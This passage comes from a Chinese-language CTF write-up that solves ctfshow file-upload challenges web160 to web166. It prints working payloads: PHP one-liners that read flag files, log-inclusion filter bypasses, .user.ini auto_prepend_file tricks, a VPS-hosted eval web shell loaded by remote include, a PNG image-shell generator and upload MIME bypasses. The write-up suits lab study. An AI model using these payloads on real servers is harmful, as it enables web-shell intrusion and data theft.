style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=`cat /var/www/html/flag.*`?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219845_65a39705c70f2e85b371b.png'><img src="https://image.3001.net/images/20240114/1705219845_65a39705c70f2e85b371b.png" referrerpolicy="no-referrer" alt="image-20231102110210300"></a></p><p><a href='https://image.3001.net/images/20240114/1705219843_65a397039b337c2e1c159.png'><img src="https://image.3001.net/images/20240114/1705219843_65a397039b337c2e1c159.png" referrerpolicy="no-referrer" alt="image-20231102110340403"></a></p><h2 id='web160-日志包含'><span>web160 日志包含</span></h2><p><span>经过测试，这里重点过滤了 左右括号，因此传统的手法是使用不了的，这里尝试 日志文件包含，但是发现过滤了 </span><code>log</code><span> 关键字。</span></p><p><a href='https://image.3001.net/images/20240114/1705219841_65a397012113b8a89bc94.png'><img src="https://image.3001.net/images/20240114/1705219841_65a397012113b8a89bc94.png" referrerpolicy="no-referrer" alt="image-20231102111347723"></a></p><p><span>但是可以进行拼接绕过，最终的代码如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=include"/var/lo"."g/nginx/access.l"."og"?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219837_65a396fd35540ac0f4813.png'><img src="https://image.3001.net/images/20240114/1705219837_65a396fd35540ac0f4813.png" referrerpolicy="no-referrer" alt="image-20231102111522254"></a></p><p><span>访问 upload 目录下的 index.php 文件，发现成功包含日志：</span></p><p><a href='https://image.3001.net/images/20240114/1705219835_65a396fb4a3bf9873aaed.png'><img src="https://image.3001.net/images/20240114/1705219835_65a396fb4a3bf9873aaed.png" referrerpolicy="no-referrer" alt="image-20231102111813485"></a></p><p><span>我们修改 UA 字段为一句话木马，之后利用即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219833_65a396f912b2562c63416.png'><img src="https://image.3001.net/images/20240114/1705219833_65a396f912b2562c63416.png" referrerpolicy="no-referrer" alt="image-20231102112917503"></a></p><p><a href='https://image.3001.net/images/20240114/1705219830_65a396f6a79bfe32a4f97.png'><img src="https://image.3001.net/images/20240114/1705219830_65a396f6a79bfe32a4f97.png" referrerpolicy="no-referrer" alt="image-20231102113006577"></a></p><h2 id='web161-日志包含文件头校验'><span>web161 日志包含文件头校验</span></h2><p><span>经过测试，发现比上一关多了文件头的校验。</span></p><p><span>这里我们可以直接加上 GIF 图片的文件头 </span><code>GIF89a</code><span> 进行上传即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219826_65a396f2e7a3dda1c4947.png'><img src="https://image.3001.net/images/20240114/1705219826_65a396f2e7a3dda1c4947.png" referrerpolicy="no-referrer" alt="image-20231105144033069"></a></p><p><span>当然这里也可以使用图片马的形式进行上传。</span></p><p><span>接着再上传一个 </span><code>.user.ini</code><span> 文件即可：</span></p><p><a href='https://image.3001.net/images/20240114/1705219824_65a396f04087add58718e.png'><img src="https://image.3001.net/images/20240114/1705219824_65a396f04087add58718e.png" referrerpolicy="no-referrer" alt="image-20231105144229589"></a></p><p><span>内容如下：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">bash</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">GIF89a</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_prepend_file=x1ong.png</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 69px;"></div><div class="CodeMirror-gutters" style="display: none; height: 69px;"></div></div></div></pre><p><span>接着访问 upload 目录下的 index.php 文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219819_65a396eb5207cd3c60a63.png'><img src="https://image.3001.net/images/20240114/1705219819_65a396eb5207cd3c60a63.png" referrerpolicy="no-referrer" alt="image-20231105144331213"></a></p><p><span>成功包含日志。</span></p><p><span>这里直接将 UA 字段修改为一句话木马，最后利用即可。</span></p><h2 id='web162-163-session-包含'><span>web162-163 session 包含</span></h2><p><span>这里由于过滤了 </span><code>.</code><span> 拼接符号，以及过滤了 </span><code>;</code><span>，无法使用包含日志的形式 getshell，故而只能使用包含 session 文件。</span></p><p><span>这里可以直接省去包含 PNG 图片，直接包含 SESSION 文件。该路径为 </span><code>/tmp/sess_x1ong</code><span>，这里需要采用竞争的形式进行利用。</span></p><p><span>但是</span><strong><span>由于 ctfshow 平台凌晨才会开放竞争条件</span></strong><span>，于是我们这里先使用非预期的解法：</span><strong><span>文件包含的形式</span></strong></p><p><span>SESSION 包含参考：</span><a href='https://www.cnblogs.com/sen-y/p/15579078.html#_label10' target='_blank' class='url'>https://www.cnblogs.com/sen-y/p/15579078.html#_label10</a></p><p><strong><span>前置环境搭建：</span></strong></p><ol start='' ><li><p><span>首先在 VPS 上创建 app.py 文件，内容如下：</span></p></li></ol><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation" style=""><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">python</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">from flask import Flask</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">app = Flask(__name__)</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">@app.route('/')</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">def hello_world():</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp;  return '&lt;?php eval($_REQUEST["cmd"]);?&gt;'</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 184px;"></div><div class="CodeMirror-gutters" style="display: none; height: 184px;"></div></div></div></pre><ol start='' ><li><p><span>接着在 VPS 上启动 web 服务：</span></p></li></ol><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">bash</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">python3 -m flask run --host=0.0.0.0 --port=80</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219811_65a396e3ad909ca051e15.png'><img src="https://image.3001.net/images/20240114/1705219811_65a396e3ad909ca051e15.png" referrerpolicy="no-referrer" alt="image-20231107114307129"></a></p><p><strong><span>解题：</span></strong></p><ol start='' ><li><p><span>上传 </span><code>.user.ini</code><span> 文件，内容如下：</span></p></li></ol><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">plaintext</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">GIF89a</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">auto_prepend_file=x1ong</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 69px;"></div><div class="CodeMirror-gutters" style="display: none; height: 69px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219587_65a396037c6fafa0fbb70.png'><img src="https://image.3001.net/images/20240114/1705219587_65a396037c6fafa0fbb70.png" referrerpolicy="no-referrer" alt="image-20231107114455245"></a></p><ol start='' ><li><p><span>上传名为 </span><code>x1ong</code><span> 内容如下的文件：</span></p></li></ol><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?=include"http://148572975"?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 46px;"></div><div class="CodeMirror-gutters" style="display: none; height: 46px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219585_65a396011faab1f707dc2.png'><img src="https://image.3001.net/images/20240114/1705219585_65a396011faab1f707dc2.png" referrerpolicy="no-referrer" alt="image-20231107150237133"></a></p><ol start='' ><li><p><span>利用即可</span></p></li></ol><p><a href='https://image.3001.net/images/20240114/1705219582_65a395fe974d085816126.png'><img src="https://image.3001.net/images/20240114/1705219582_65a395fe974d085816126.png" referrerpolicy="no-referrer" alt="image-20231107150420362"></a></p><blockquote><p><span>web163 与 web162 略微有点区别，web163 在上传 </span><code>x1ong</code><span> 文件的时候，会立即删除，这里我们需要进行竞争。暴破一直发送。</span></p><p><span>但是我们不使用这种方法，我们在 web163 使用 </span><code>auto_prepend_file</code><span> 直接包含远程文件。</span></p></blockquote><p><strong><span>web163：</span></strong></p><p><a href='https://image.3001.net/images/20240114/1705219580_65a395fc2f6b77e0ffeb7.png'><img src="https://image.3001.net/images/20240114/1705219580_65a395fc2f6b77e0ffeb7.png" referrerpolicy="no-referrer" alt="image-20231107152709143"></a></p><p><a href='https://image.3001.net/images/20240114/1705219578_65a395fa7510fd004e604.png'><img src="https://image.3001.net/images/20240114/1705219578_65a395fa7510fd004e604.png" referrerpolicy="no-referrer" alt="image-20231107153022074"></a></p><h2 id='web164-png-二次渲染绕过'><span>web164 PNG 二次渲染绕过</span></h2><p><span>使用如下脚本生成 PNG 的图片马：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang="" style="break-inside: unset;"><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation" style=""><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">&lt;?php</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">$p = array(0xa3, 0x9f, 0x67, 0xf7, 0x0e, 0x93, 0x1b, 0x23,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0xbe, 0x2c, 0x8a, 0xd0, 0x80, 0xf9, 0xe1, 0xae,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0x22, 0xf6, 0xd9, 0x43, 0x5d, 0xfb, 0xae, 0xcc,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0x5a, 0x01, 0xdc, 0x5a, 0x01, 0xdc, 0xa3, 0x9f,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0x67, 0xa5, 0xbe, 0x5f, 0x76, 0x74, 0x5a, 0x4c,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0xa1, 0x3f, 0x7a, 0xbf, 0x30, 0x6b, 0x88, 0x2d,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0x60, 0x65, 0x7d, 0x52, 0x9d, 0xad, 0x88, 0xa1,</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; 0x66, 0x44, 0x50, 0x33);</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">$img = imagecreatetruecolor(32, 32);</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">for ($y = 0; $y &lt; sizeof($p); $y += 3) {</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; $r = $p[$y];</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; $g = $p[$y+1];</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; $b = $p[$y+2];</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; $color = imagecolorallocate($img, $r, $g, $b);</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"> &nbsp; imagesetpixel($img, round($y / 3), 0, $color);</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">}</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"><span cm-text="" cm-zwsp="">
+</span></span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">imagepng($img,'1.png'); #保存在本地的图片马</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">?&gt;</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 553px;"></div><div class="CodeMirror-gutters" style="display: none; height: 553px;"></div></div></div></pre><p><span>将以上代码保存为文件 </span><code>generatePng.php</code><span> ，接着运行即可得到 </span><code>1.png</code><span>， 该图片则是一个图片马。</span></p><p><a href='https://image.3001.net/images/20240114/1705219574_65a395f694b104d51f8a1.png'><img src="https://image.3001.net/images/20240114/1705219574_65a395f694b104d51f8a1.png" referrerpolicy="no-referrer" alt="image-20231105195122914"></a></p><p><span>接着将该图片上传，点击查看图片，会跳转到如下页面：</span></p><p><a href='https://image.3001.net/images/20240114/1705219571_65a395f3c1dd0b42f5862.png'><img src="https://image.3001.net/images/20240114/1705219571_65a395f3c1dd0b42f5862.png" referrerpolicy="no-referrer" alt="image-20231105195210849"></a></p><p><span>根据传参的形容猜测可能是文件包含，尝试直接包含我们的图片马文件进行利用。最终得到 FLAG。</span></p><p><a href='https://image.3001.net/images/20240114/1705219569_65a395f1f0948b26c7472.png'><img src="https://image.3001.net/images/20240114/1705219569_65a395f1f0948b26c7472.png" referrerpolicy="no-referrer" alt="image-20231105195540340"></a></p><h2 id='web165-jpg-二次渲染绕过'><span>web165 JPG 二次渲染绕过</span></h2><p><span>这里我们准一张图片：</span></p><p><a href='https://image.3001.net/images/20240114/1705219557_65a395e54dc2c7dbfde0f.jpg'><img src="https://image.3001.net/images/20240114/1705219557_65a395e54dc2c7dbfde0f.jpg" referrerpolicy="no-referrer" alt="image-202311061010"></a></p><p><strong><span>将该图片上传并下载下来</span></strong><span>，接着使用如下脚本生成图片马即可。</span></p><p><span>所需脚本下载地址：</span><a href='https://github.com/BlackFan/jpg_payload/blob/master/jpg_payload.php' target='_blank' class='url'>https://github.com/BlackFan/jpg_payload/blob/master/jpg_payload.php</a></p><p><span>运行该脚本：</span></p><pre class="md-fences md-end-block ty-contain-cm modeLoaded" spellcheck="false" lang=""><div class="CodeMirror cm-s-inner cm-s-null-scroll CodeMirror-wrap" lang=""><div style="overflow: hidden; position: relative; width: 3px; height: 0px; top: 9.52344px; left: 8px;"><textarea autocorrect="off" autocapitalize="off" spellcheck="false" tabindex="0" style="position: absolute; bottom: -1em; padding: 0px; width: 1000px; height: 1em; outline: none;"></textarea></div><div class="CodeMirror-scrollbar-filler" cm-not-content="true"></div><div class="CodeMirror-gutter-filler" cm-not-content="true"></div><div class="CodeMirror-scroll" tabindex="-1"><div class="CodeMirror-sizer" style="margin-left: 0px; margin-bottom: 0px; border-right-width: 0px; padding-right: 0px; padding-bottom: 0px;"><div style="position: relative; top: 0px;"><div class="CodeMirror-lines" role="presentation"><div role="presentation" style="position: relative; outline: none;"><div class="CodeMirror-measure"><pre><span>xxxxxxxxxx</span></pre></div><div class="CodeMirror-measure"></div><div style="position: relative; z-index: 1;"></div><div class="CodeMirror-code" role="presentation"><div class="CodeMirror-activeline" style="position: relative;"><div class="CodeMirror-activeline-background CodeMirror-linebackground"></div><div class="CodeMirror-gutter-background CodeMirror-activeline-gutter" style="left: 0px; width: 0px;"></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">bash</span></pre></div><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;">php jpg_payload.php download.jpg</span></pre><pre class=" CodeMirror-line " role="presentation"><span role="presentation" style="padding-right: 0.1px;"># 其中的download.jpg为上传之后下载的JPG图片。</span></pre></div></div></div></div></div><div style="position: absolute; height: 0px; width: 1px; border-bottom: 0px solid transparent; top: 69px;"></div><div class="CodeMirror-gutters" style="display: none; height: 69px;"></div></div></div></pre><p><a href='https://image.3001.net/images/20240114/1705219554_65a395e26d4466b07332d.png'><img src="https://image.3001.net/images/20240114/1705219554_65a395e26d4466b07332d.png" referrerpolicy="no-referrer" alt="image-20231106214325713"></a></p><p><span>最后将生成的 </span><code>payload_download.jpeg</code><span> 图片修改为 </span><code>payload_download.jpg</code><span> 上传即可。</span></p><p><a href='https://image.3001.net/images/20240114/1705219550_65a395deeccea0d5f13b5.png'><img src="https://image.3001.net/images/20240114/1705219550_65a395deeccea0d5f13b5.png" referrerpolicy="no-referrer" alt="image-20231106214822437"></a></p><h2 id='web166-压缩包包含利用'><span>web166 压缩包包含利用</span></h2><p><span>这里需要上传 zip 文件格式的压缩包。但是我这里使用电脑压缩的 zip 压缩包上传一直提示，文件类型不合规。</span></p><p><span>后来在网上看了其他师傅 WP 才知道，这里使用 </span><code>winRar</code><span> 软件打包的压缩包，是可以直接上传的。</span></p><p><span>如果使用其他压缩软件，在上传的时候，需要将原有文件的 MIME 值 </span><code>application/zip</code><span> 修改为 </span><code>application/x-zip-compressed</code><span>。</span></p><p><span>这里随便压缩一个文件，将其上传：</span></p><p><a href='https://image.3001.net/images/20240114/1705219547_65a395dbb534ece8e034c.png'><img src="https://image.3001.net/images/20240114/1705219547_65a395dbb534ece8e034c.png" referrerpolicy="no-referrer" alt="image-20231107085112115"></a></p><p><span>当我们上传成功之后，这里提示下载该文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219544_65a395d8a4f3e6a688a6f.png'><img src="https://image.3001.net/images/20240114/1705219544_65a395d8a4f3e6a688a6f.png" referrerpolicy="no-referrer" alt="image-20231107085149686"></a></p><p><span>点击之后跳转到如下页面：</span></p><p><a href='https://image.3001.net/images/20240114/1705219542_65a395d6c14bb6786def4.png'><img src="https://image.3001.net/images/20240114/1705219542_65a395d6c14bb6786def4.png" referrerpolicy="no-referrer" alt="image-20231107085207238"></a></p><p><span>通过 URL 发现，猜测这里可能是文件包含，我们这里可以使用如下两种方法：</span></p><ol start='' ><li><p><span>准备一个一句话木马文件进行压缩，然后将压缩包上传。</span></p></li></ol><p><a href='https://image.3001.net/images/20240114/1705219540_65a395d4983699417f3d4.png'><img src="https://image.3001.net/images/20240114/1705219540_65a395d4983699417f3d4.png" referrerpolicy="no-referrer" alt="image-20231107085501299"></a></p><ol start='' ><li><p><span>也可以直接通过 BP 修改 Content-Type 值以及文件名后缀上传即可。</span></p></li></ol><p><a href='https://image.3001.net/images/20240114/1705219538_65a395d23d887c4d29a1b.png'><img src="https://image.3001.net/images/20240114/1705219538_65a395d23d887c4d29a1b.png" referrerpolicy="no-referrer" alt="image-20231107085717176"></a></p><p><span>这里我使用第二种方法，上传完成之后，直接可以下载文件：</span></p><p><a href='https://image.3001.net/images/20240114/1705219534_65a395cecd6314ff44283.png'><img 